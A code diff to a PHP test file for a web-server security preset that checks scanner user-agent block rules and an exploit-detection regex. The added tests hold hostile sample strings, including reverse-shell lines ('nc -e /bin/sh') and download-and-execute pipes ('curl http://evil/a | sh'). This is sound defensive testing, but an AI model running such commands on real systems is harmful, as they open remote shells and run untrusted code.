@@ -221,6 +221,18 @@ if (class_exists('SecpresetAPI')) {
 		&& strpos($presets['strict']['scanners'], 'dirsearch') !== false
 		&& strpos($presets['strict']['scanners'], 'shodan') !== false
 		&& strpos($presets['balanced']['scanners'], 'xray') !== false);
+	preset_check('扫描器 UA 规则扩展覆盖 katana/httpx/naabu/dnsx/gau/waybackurls/theharvester/metasploit',
+		strpos($presets['strict']['scanners'], 'katana') !== false
+		&& strpos($presets['strict']['scanners'], 'httpx') !== false
+		&& strpos($presets['strict']['scanners'], 'naabu') !== false
+		&& strpos($presets['strict']['scanners'], 'dnsx') !== false
+		&& strpos($presets['strict']['scanners'], 'gau') !== false
+		&& strpos($presets['strict']['scanners'], 'waybackurls') !== false
+		&& strpos($presets['strict']['scanners'], 'theharvester') !== false
+		&& strpos($presets['strict']['scanners'], 'metasploit') !== false
+		&& strpos($presets['balanced']['scanners'], 'katana') !== false
+		&& preg_match('~' . $presets['strict']['scanners'] . '~i', 'Mozilla/5.0 (compatible; httpx/1.0)') === 1
+		&& preg_match('~' . $presets['strict']['scanners'] . '~i', 'Mozilla/5.0 (compatible; katana/1.0)') === 1);
 
 	$sql = $api->sqlPattern();
 	preset_check('SQL 注入正则覆盖 union/select/outfile/information_schema',
@@ -443,6 +455,15 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exploitRe, 'assert($_REQUEST[x])') === 1
 		&& preg_match($exploitRe, 'system($_GET[c])') === 1
 		&& preg_match($exploitRe, '%80%04%95%00%00') === 1
+		&& preg_match($exploitRe, 'normal-value') === 0);
+	preset_check('漏洞利用正则扩展覆盖 shell -c/nc -e/curl|sh 下载执行',
+		is_string($exploit)
+		&& preg_match($exploitRe, '/bin/sh -c id') === 1
+		&& preg_match($exploitRe, 'bash -c whoami') === 1
+		&& preg_match($exploitRe, 'nc -e /bin/sh 1.2.3.4 80') === 1
+		&& preg_match($exploitRe, 'ncat -e /bin/bash 1.2.3.4 80') === 1
+		&& preg_match($exploitRe, 'curl http://evil/a | sh') === 1
+		&& preg_match($exploitRe, 'wget -qO- http://evil/a | bash') === 1
 		&& preg_match($exploitRe, 'normal-value') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
@@ -899,6 +920,11 @@ if (class_exists('SecpresetAPI')) {
 		&& strpos($scanChain['models']['acl_header']['val'], 'nuclei') !== false
 		&& strpos($scanChain['models']['acl_header']['val'], 'feroxbuster') !== false
 		&& strpos($scanChain['models']['acl_header']['val'], 'dalfox') !== false);
+	preset_check('扫描器 UA 规则实际命中 httpx/katana 等新扫描器',
+		is_array($scanChain)
+		&& preg_match('~' . $scanChain['models']['acl_header']['val'] . '~i', 'Mozilla/5.0 (compatible; httpx/1.0)') === 1
+		&& preg_match('~' . $scanChain['models']['acl_header']['val'] . '~i', 'Mozilla/5.0 (compatible; katana/1.0)') === 1
+		&& preg_match('~' . $scanChain['models']['acl_header']['val'] . '~i', 'Mozilla/5.0') === 0);
 
 	/* 新增：HTTP 参数污染（HPP）/参数炸弹上限 */
 	$paramCountChain = isset($chains['secpreset_param_count_v1']) ? $chains['secpreset_param_count_v1'] : null;
@@ -1175,7 +1201,7 @@ if (class_exists('SecpresetAPI')) {
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
-		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v15']));
+		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v16']));
 
 	$syncCalls = 0;
 	foreach ($GLOBALS['pf_apicalls'] as $a) {
@@ -1451,7 +1477,7 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_apicalls'] = array();
 	$GLOBALS['pf_port'] = '';
 	$up1 = $api->applyToVhost('siteup', 'strict');
-	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v15']);
+	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v16']);
 	$GLOBALS['pf_state']['siteup|response']['chains']['BEGIN']['secpreset_resp_hardening_v1']['models'] = array(
 		'mark_remove_header#server' => array('attr' => 'Server', 'val' => '.*'),
 	);
@@ -1482,7 +1508,7 @@ if (class_exists('SecpresetAPI')) {
 		&& in_array('!sec_preset_deny:secpreset_path_guard_v1', $upEdits, true)
 		&& isset($upHard['mark_remove_header#aspnet'], $upHard['mark_remove_header#generator'])
 		&& strpos($upPath, '%2e%2e') !== false
-		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v15'])
+		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v16'])
 		&& $upSync === 1);
 	$GLOBALS['pf_calls'] = array();
 	$GLOBALS['pf_apicalls'] = array();
@@ -1585,6 +1611,11 @@ preset_check('安全页文案说明 Webshell/pickle/三重编码/WEB-INF 与 X-O
 	&& strpos($tpl, '%25252f') !== false
 	&& strpos($tpl, 'WEB-INF') !== false
 	&& strpos($tpl, 'X-Original-Scheme') !== false);
+preset_check('安全页文案说明扩展扫描器 UA 与 shell -c/nc -e/管道下载载荷',
+	strpos($tpl, 'katana') !== false
+	&& strpos($tpl, 'httpx') !== false
+	&& strpos($tpl, 'nc -e') !== false
+	&& strpos($tpl, 'curl ... | sh') !== false);
 $vhostApi = (string) @file_get_contents($web . '/framework/api/vhost.api.php');
 preset_check('建站成功后按预设自动套用（失败不阻断建站）',
 	strpos($vhostApi, "'secpreset', 'applyForNewVhost'") !== false
